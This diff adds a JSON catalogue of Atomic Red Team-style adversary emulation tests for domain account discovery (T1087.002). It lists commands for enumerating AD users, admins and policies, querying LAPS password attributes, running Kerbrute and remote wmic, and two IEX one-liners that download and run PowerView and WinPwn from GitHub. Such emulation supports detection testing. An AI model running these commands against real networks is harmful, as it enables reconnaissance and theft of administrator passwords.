@@ -1,0 +1,151 @@
+{
+  "ID": "T1087.002",
+  "Title": "Account Discovery: Domain Account",
+  "Description": "Adversaries enumerate domain accounts, groups, logged-on users, and Active Directory attributes (such as administrators, password policies, and LAPS attributes) using native Windows tools, PowerShell, ADSI, and third-party utilities like AdFind, ADRecon, PowerView, WinPwn, Kerbrute, and LDAP-based tools to identify valid accounts and gather information useful for further targeting.",
+  "atomic_tests": [
+    {
+      "title": "Enumerate all accounts (Domain)",
+      "auto_generated_guid": "6fbc9e68-5ad7-444a-bd11-8bf3136c477e",
+      "description": "Enumerates all domain user accounts and groups using net commands.",
+      "command": "net user /domain\nnet group /domain\n"
+    },
+    {
+      "title": "Enumerate all accounts via PowerShell (Domain)",
+      "auto_generated_guid": "8b8a6449-be98-4f42-afd2-dedddc7453b2",
+      "description": "Enumerates domain user accounts, local group members, and all AD users via PowerShell.",
+      "command": "net user /domain\nget-localgroupmember -group Users\nget-aduser -filter *\n"
+    },
+    {
+      "title": "Enumerate logged on users via CMD (Domain)",
+      "auto_generated_guid": "161dcd85-d014-4f5e-900c-d3eaae82a0f7",
+      "description": "Queries a remote system to display currently logged on users.",
+      "command": "query user /SERVER:#{computer_name}\n"
+    },
+    {
+      "title": "Automated AD Recon (ADRecon)",
+      "auto_generated_guid": "95018438-454a-468c-a0fa-59c800149b59",
+      "description": "Runs ADRecon to extract and combine Active Directory environment information into a report.",
+      "command": "Invoke-Expression \"#{adrecon_path}\"\n"
+    },
+    {
+      "title": "Adfind -Listing password policy",
+      "auto_generated_guid": "736b4f53-f400-4c22-855d-1a6b5a551600",
+      "description": "Uses AdFind to query the local Active Directory password policy.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" #{optional_args} -default -s base lockoutduration lockoutthreshold lockoutobservationwindow maxpwdage minpwdage minpwdlength pwdhistorylength pwdproperties\n"
+    },
+    {
+      "title": "Adfind - Enumerate Active Directory Admins",
+      "auto_generated_guid": "b95fd967-4e62-4109-b48d-265edfd28c3a",
+      "description": "Uses AdFind to enumerate Active Directory admin accounts via the admincountdmp switch.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" -sc admincountdmp #{optional_args}\n"
+    },
+    {
+      "title": "Adfind - Enumerate Active Directory User Objects",
+      "auto_generated_guid": "e1ec8d20-509a-4b9a-b820-06c9b2da8eb7",
+      "description": "Uses AdFind to enumerate all Active Directory user objects.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" -f (objectcategory=person) #{optional_args}\n"
+    },
+    {
+      "title": "Adfind - Enumerate Active Directory Exchange AD Objects",
+      "auto_generated_guid": "5e2938fb-f919-47b6-8b29-2f6a1f718e99",
+      "description": "Uses AdFind to enumerate Active Directory Exchange-related objects.",
+      "command": "\"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" -sc exchaddresses #{optional_args}\n"
+    },
+    {
+      "title": "Enumerate Default Domain Admin Details (Domain)",
+      "auto_generated_guid": "c70ab9fd-19e2-4e02-a83c-9cfa8eaa8fef",
+      "description": "Enumerates details of the built-in domain Administrator account.",
+      "command": "net user administrator /domain\n"
+    },
+    {
+      "title": "Enumerate Active Directory for Unconstrained Delegation",
+      "auto_generated_guid": "46f8dbe9-22a5-4770-8513-66119c5be63b",
+      "description": "Queries Active Directory for computer objects with the TRUSTED_FOR_DELEGATION UserAccountControl flag set.",
+      "command": "Get-ADObject -LDAPFilter '(UserAccountControl:1.2.840.113556.1.4.803:=#{uac_prop})' -Server #{domain}\n"
+    },
+    {
+      "title": "Get-DomainUser with PowerView",
+      "auto_generated_guid": "93662494-5ed7-4454-a04c-8c8372808ac2",
+      "description": "Downloads and runs PowerView's Get-DomainUser to list domain users.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1' -UseBasicParsing); Get-DomainUser -verbose\n"
+    },
+    {
+      "title": "Enumerate Active Directory Users with ADSISearcher",
+      "auto_generated_guid": "02e8be5a-3065-4e54-8cc8-a14d138834d3",
+      "description": "Uses the ADSISearcher type accelerator to enumerate Active Directory user objects.",
+      "command": "([adsisearcher]\"objectcategory=user\").FindAll(); ([adsisearcher]\"objectcategory=user\").FindOne()\n"
+    },
+    {
+      "title": "Enumerate Linked Policies In ADSISearcher Discovery",
+      "auto_generated_guid": "7ab0205a-34e4-4a44-9b04-e1541d1a57be",
+      "description": "Uses ADSISearcher to enumerate organizational units and their linked group policies.",
+      "command": "(([adsisearcher]'(objectcategory=organizationalunit)').FindAll()).Path | %{if(([ADSI]\"$_\").gPlink){Write-Host \"[+] OU Path:\"([ADSI]\"$_\").Path;$a=((([ADSI]\"$_\").gplink) -replace \"[[;]\" -split \"]\");for($i=0;$i -lt $a.length;$i++){if($a[$i]){Write-Host \"Policy Path[$i]:\"([ADSI]($a[$i]).Substring(0,$a[$i].length-1)).Path;Write-Host \"Policy Name[$i]:\"([ADSI]($a[$i]).Substring(0,$a[$i].length-1)).DisplayName} };Write-Output \"`n\" }}\n"
+    },
+    {
+      "title": "Enumerate Root Domain linked policies Discovery",
+      "auto_generated_guid": "00c652e2-0750-4ca6-82ff-0204684a6fe4",
+      "description": "Uses ADSISearcher to enumerate the root domain and its linked group policies.",
+      "command": "(([adsisearcher]'').SearchRooT).Path | %{if(([ADSI]\"$_\").gPlink){Write-Host \"[+] Domain Path:\"([ADSI]\"$_\").Path;$a=((([ADSI]\"$_\").gplink) -replace \"[[;]\" -split \"]\");for($i=0;$i -lt $a.length;$i++){if($a[$i]){Write-Host \"Policy Path[$i]:\"([ADSI]($a[$i]).Substring(0,$a[$i].length-1)).Path;Write-Host \"Policy Name[$i]:\"([ADSI]($a[$i]).Substring(0,$a[$i].length-1)).DisplayName} };Write-Output \"`n\" }}\n"
+    },
+    {
+      "title": "WinPwn - generaldomaininfo",
+      "auto_generated_guid": "ce483c35-c74b-45a7-a670-631d1e69db3d",
+      "description": "Downloads WinPwn and runs its generaldomaininfo function to gather general domain information.",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\ngeneraldomaininfo -noninteractive -consoleoutput"
+    },
+    {
+      "title": "Kerbrute - userenum",
+      "auto_generated_guid": "f450461c-18d1-4452-9f0d-2c42c3f08624",
+      "description": "Uses Kerbrute's userenum function to enumerate valid Active Directory usernames against a domain controller.",
+      "command": "cd \"PathToAtomicsFolder\\..\\ExternalPayloads\"\n.\\kerbrute.exe userenum -d #{Domain} --dc #{DomainController} \"PathToAtomicsFolder\\..\\ExternalPayloads\\username.txt\""
+    },
+    {
+      "title": "Wevtutil - Discover NTLM Users Remote",
+      "auto_generated_guid": "b8a563d4-a836-4993-a74e-0a19b8481bfe",
+      "description": "Remotely uses wmic and wevtutil to export NTLM authentication events (event ID 4776) from a domain controller.",
+      "command": "$target = $env:LOGONSERVER\n$target = $target.Trim(\"\\\\\")\n$IpAddress = [System.Net.Dns]::GetHostAddresses($target) | select IPAddressToString -ExpandProperty IPAddressToString\nwmic.exe /node:$IpAddress process call create 'wevtutil epl Security C:\\\\ntlmusers.evtx /q:\\\"Event[System[(EventID=4776)]]\"'"
+    },
+    {
+      "title": "Suspicious LAPS Attributes Query with Get-ADComputer all properties",
+      "auto_generated_guid": "394012d9-2164-4d4f-b9e5-acf30ba933fe",
+      "description": "Uses Get-ADComputer to query all properties of a computer object, including Microsoft LAPS attributes.",
+      "command": "Get-ADComputer #{hostname} -Properties *"
+    },
+    {
+      "title": "Suspicious LAPS Attributes Query with Get-ADComputer ms-Mcs-AdmPwd property",
+      "auto_generated_guid": "6e85bdf9-7bc4-4259-ac0f-f0cb39964443",
+      "description": "Uses Get-ADComputer to specifically query the Microsoft LAPS password attributes.",
+      "command": "Get-ADComputer #{hostname} -Properties ms-Mcs-AdmPwd, ms-Mcs-AdmPwdExpirationTime"
+    },
+    {
+      "title": "Suspicious LAPS Attributes Query with Get-ADComputer all properties and SearchScope",
+      "auto_generated_guid": "ffbcfd62-15d6-4989-a21a-80bfc8e58bb5",
+      "description": "Uses Get-ADComputer with a subtree SearchScope to query all properties, including LAPS attributes, for all computers.",
+      "command": "Get-adcomputer -SearchScope subtree -filter \"name -like '*'\" -Properties *"
+    },
+    {
+      "title": "Suspicious LAPS Attributes Query with adfind all properties",
+      "auto_generated_guid": "abf00f6c-9983-4d9a-afbc-6b1c6c6448e1",
+      "description": "Uses AdFind to query all attributes of computer objects, including LAPS attributes.",
+      "command": "& \"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" #{optional_args} -h #{domain} -s subtree -f \"objectclass=computer\" *\n"
+    },
+    {
+      "title": "Suspicious LAPS Attributes Query with adfind ms-Mcs-AdmPwd",
+      "auto_generated_guid": "51a98f96-0269-4e09-a10f-e307779a8b05",
+      "description": "Uses AdFind to query specifically the Microsoft LAPS password attributes on computer objects.",
+      "command": "& \"PathToAtomicsFolder\\..\\ExternalPayloads\\AdFind.exe\" #{optional_args} -h #{domain} -s subtree -f \"objectclass=computer\" ms-Mcs-AdmPwd, ms-Mcs-AdmPwdExpirationTime\n"
+    },
+    {
+      "title": "Active Directory Domain Search",
+      "auto_generated_guid": "096b6d2a-b63f-4100-8fa0-525da4cd25ca",
+      "description": "Uses ldapsearch to query Active Directory user distinguished names from the Users container.",
+      "command": "ldapsearch -H ldap://#{domain}.#{top_level_domain}:389 -x -D #{user} -w #{password} -b \"CN=Users,DC=#{domain},DC=#{top_level_domain}\" -s sub -a always -z 1000 dn\n"
+    },
+    {
+      "title": "Account Enumeration with LDAPDomainDump",
+      "auto_generated_guid": "a54d497e-8dbe-4558-9895-44944baa395f",
+      "description": "Uses LDAPDomainDump to enumerate and dump account information from a domain via LDAP.",
+      "command": "ldapdomaindump -u #{username} -p #{password} #{target_ip} -o /tmp/T1087"
+    }
+  ]
+}
